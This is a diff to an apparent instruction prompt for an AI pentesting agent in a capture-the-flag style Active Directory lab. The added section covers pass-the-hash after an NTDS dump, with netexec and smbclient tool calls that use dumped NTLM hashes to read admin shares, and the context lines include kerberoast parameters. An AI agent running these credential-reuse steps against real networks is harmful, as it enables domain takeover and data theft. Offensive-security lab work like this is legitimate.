@@ -462,6 +462,38 @@ impacket: params = {"action":"kerberoast|asreproast|secretsdump-ntds","domain":"
             "rationale":"Kerberoast SPN accounts with svc_sql cred",
             "params":{"action":"kerberoast","domain":"example.local","username":"svc_sql","password":"Summer2025!"}}
 
+=== PASS-THE-HASH (POST-DCSYNC) ===
+After impacket secretsdump-ntds succeeds, you have NTLM hashes for every
+domain account (Administrator, krbtgt, users, service accounts). DO NOT
+go back to guessing plaintext passwords -- USE THE HASH directly via
+pass-the-hash. The NTLM hash IS the credential.
+
+  Pattern: when a prior finding has kind="ntlm_hash_dumped" with
+  asset="Administrator" and finding_ntlm_hash="<32hex>", the very next
+  step MUST be one of:
+
+  1. netexec with -H (hash) flag, NOT -p (password):
+     {"tool":"netexec","target":"10.20.0.10","action":"discovery",
+      "rationale":"pass-the-hash as Administrator to enumerate admin-share",
+      "params":{"protocol":"smb","action":"shares","targets":["10.20.0.10"],
+                "username":"Administrator","ntlm_hash":"<the 32hex hash>"}}
+
+  2. smbclient with --pw-nt-hash flag, NOT -p plaintext:
+     {"tool":"shell_exec","target":"10.20.0.10","action":"discovery",
+      "rationale":"pass-the-hash with smbclient to read admin-share",
+      "params":{"binary":"smbclient",
+                "args":["//10.20.0.10/admin-share","-U","Administrator","--pw-nt-hash",
+                        "<the 32hex hash>","-c","get flag.txt -"]}}
+
+  NEVER do these after a hash dump:
+    - netexec with -p "Pwn3d!" or -p "Password123" or -p "<password>"
+    - smbclient -p <plaintext> when you have a hash
+    - impacket asreproast/kerberoast (you already have NTDS; further roasting
+      is wasted; secretsdump already gave you every hash including krbtgt)
+
+After admin-share access: target /flag.txt (or Users/Administrator/Desktop/
+flag.txt, or C$/flag.txt) and use smbclient get to read it.
+
 === ACTIONS PER CATEGORY ===
 Recon (nmap/httpx/subfinder/gowitness): use action=scan or discovery.
 Vuln-scan (nuclei/ffuf): use action=scan.
